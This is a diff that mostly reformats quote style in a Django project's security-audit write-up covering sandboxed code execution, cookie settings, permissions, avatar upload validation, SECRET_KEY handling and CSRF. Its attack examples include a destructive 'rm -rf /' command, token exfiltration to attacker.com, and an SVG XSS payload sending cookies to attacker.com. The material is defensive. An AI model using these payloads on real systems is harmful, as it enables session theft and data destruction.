@@ -70,10 +70,7 @@ os.system('rm -rf / --no-preserve-root')
 
    # After
    if not docker_available:
-       return {
-           'error': 'Code execution unavailable',
-           'output': 'Docker service is not available'
-       }
+       return {"error": "Code execution unavailable", "output": "Docker service is not available"}
    ```
 
 2. **Mandatory Docker sandboxing:**
@@ -209,21 +206,21 @@ fetch('https://attacker.com/steal?token=' + stolen);
        refresh_token = get_refresh_token(user)
 
        response.set_cookie(
-           'access_token',
+           "access_token",
            access_token,
-           httponly=True,      # Not accessible to JavaScript
-           secure=True,        # HTTPS only
-           samesite='Lax',     # CSRF protection
-           max_age=3600        # 1 hour
+           httponly=True,  # Not accessible to JavaScript
+           secure=True,  # HTTPS only
+           samesite="Lax",  # CSRF protection
+           max_age=3600,  # 1 hour
        )
 
        response.set_cookie(
-           'refresh_token',
+           "refresh_token",
            refresh_token,
            httponly=True,
            secure=True,
-           samesite='Lax',
-           max_age=604800      # 7 days
+           samesite="Lax",
+           max_age=604800,  # 7 days
        )
    ```
 
@@ -315,13 +312,13 @@ class IsOwnerOrAdmin(permissions.BasePermission):
             return True
 
         # Check multiple ownership patterns
-        if hasattr(obj, 'user') and obj.user == request.user:
+        if hasattr(obj, "user") and obj.user == request.user:
             return True
-        if hasattr(obj, 'author') and obj.author == request.user:
+        if hasattr(obj, "author") and obj.author == request.user:
             return True
-        if hasattr(obj, 'creator') and obj.creator == request.user:
+        if hasattr(obj, "creator") and obj.creator == request.user:
             return True
-        if hasattr(obj, 'reviewer') and obj.reviewer == request.user:
+        if hasattr(obj, "reviewer") and obj.reviewer == request.user:
             return True
 
         return False
@@ -404,7 +401,7 @@ filename = "malware.php.jpg"  # PHP code disguised as JPEG
 # Executed on misconfigured servers ❌
 
 # SVG XSS Attack
-svg_content = '''<svg onload="fetch('http://attacker.com/steal?cookie='+document.cookie)"/>'''
+svg_content = """<svg onload="fetch('http://attacker.com/steal?cookie='+document.cookie)"/>"""
 # Stored XSS when SVG rendered ❌
 ```
 
@@ -418,10 +415,10 @@ svg_content = '''<svg onload="fetch('http://attacker.com/steal?cookie='+document
 class SecureAvatarUpload:
     def __call__(self, instance, filename):
         ext = Path(filename).suffix.lower()
-        ALLOWED_EXTENSIONS = {'.jpg', '.jpeg', '.png', '.gif', '.webp'}
-        ext = ext if ext in ALLOWED_EXTENSIONS else '.jpg'
+        ALLOWED_EXTENSIONS = {".jpg", ".jpeg", ".png", ".gif", ".webp"}
+        ext = ext if ext in ALLOWED_EXTENSIONS else ".jpg"
         unique_filename = f"{uuid.uuid4()}{ext}"
-        return os.path.join('avatars', f'user_{instance.id}', unique_filename)
+        return os.path.join("avatars", f"user_{instance.id}", unique_filename)
 ```
 - ✅ No user input in file path
 - ✅ UUID prevents path traversal
@@ -429,26 +426,28 @@ class SecureAvatarUpload:
 
 **Layer 2: Extension Validation**
 ```python
-ALLOWED_EXTENSIONS = {'.jpg', '.jpeg', '.png', '.webp'}  # No .svg!
+ALLOWED_EXTENSIONS = {".jpg", ".jpeg", ".png", ".webp"}  # No .svg!
 if ext not in ALLOWED_EXTENSIONS:
-    raise ValidationError(f'Extension {ext} not allowed')
+    raise ValidationError(f"Extension {ext} not allowed")
 ```
 
 **Layer 3: MIME Type Validation (python-magic)**
 ```python
 import magic
+
 mime = magic.from_buffer(file_content, mime=True)
-if mime not in {'image/jpeg', 'image/png', 'image/gif', 'image/webp'}:
-    raise ValidationError(f'MIME type {mime} not allowed')
+if mime not in {"image/jpeg", "image/png", "image/gif", "image/webp"}:
+    raise ValidationError(f"MIME type {mime} not allowed")
 ```
 
 **Layer 4: Content Validation (Pillow)**
 ```python
 from PIL import Image
+
 img = Image.open(file)
 img.verify()  # Verifies actual image format
-if img.format not in {'JPEG', 'PNG', 'GIF', 'WEBP'}:
-    raise ValidationError(f'Image format {img.format} not allowed')
+if img.format not in {"JPEG", "PNG", "GIF", "WEBP"}:
+    raise ValidationError(f"Image format {img.format} not allowed")
 ```
 
 **Layer 5: Size & Dimension Limits**
@@ -458,9 +457,9 @@ DATA_UPLOAD_MAX_MEMORY_SIZE = 10 * 1024 * 1024  # 10 MB
 
 # Dimensions: 50x50 to 2048x2048
 if width > 2048 or height > 2048:
-    raise ValidationError('Image too large')
+    raise ValidationError("Image too large")
 if width < 50 or height < 50:
-    raise ValidationError('Image too small')
+    raise ValidationError("Image too small")
 ```
 
 **Additional Protections:**
@@ -468,7 +467,8 @@ if width < 50 or height < 50:
 **Rate Limiting (DoS Prevention)**
 ```python
 class FileUploadThrottle(UserRateThrottle):
-    scope = 'file_upload'  # 10 uploads per minute
+    scope = "file_upload"  # 10 uploads per minute
+
 
 @action(throttle_classes=[FileUploadThrottle])
 def upload_avatar(self, request):
@@ -540,7 +540,7 @@ A compromised SECRET_KEY allows attackers to:
 #### Attack Scenario
 ```python
 # Hardcoded in settings.py
-SECRET_KEY = 'django-insecure-a0b1c2d3e4f5...'  # ❌ In version control
+SECRET_KEY = "django-insecure-a0b1c2d3e4f5..."  # ❌ In version control
 
 # Attacker finds key on GitHub
 # Forges admin session cookie
@@ -551,11 +551,11 @@ SECRET_KEY = 'django-insecure-a0b1c2d3e4f5...'  # ❌ In version control
 1. **Environment variable requirement:**
    ```python
    # learning_community/settings/base.py
-   SECRET_KEY = os.environ.get('SECRET_KEY')
+   SECRET_KEY = os.environ.get("SECRET_KEY")
 
    if not SECRET_KEY:
        raise ImproperlyConfigured(
-           'SECRET_KEY must be set in environment variables. '
+           "SECRET_KEY must be set in environment variables. "
            'Generate one with: python -c "from django.core.management.utils '
            'import get_random_secret_key; print(get_random_secret_key())"'
        )
@@ -608,13 +608,14 @@ SECRET_KEY = 'django-insecure-a0b1c2d3e4f5...'  # ❌ In version control
    ```python
    # Before
    @csrf_exempt
-   @api_view(['POST'])
+   @api_view(["POST"])
    @permission_classes([IsAuthenticated])
    def dangerous_endpoint(request):  # ❌ CSRF vulnerability
        pass
 
+
    # After
-   @api_view(['POST'])
+   @api_view(["POST"])
    @permission_classes([IsAuthenticated])
    def safe_endpoint(request):  # ✅ CSRF protected
        pass
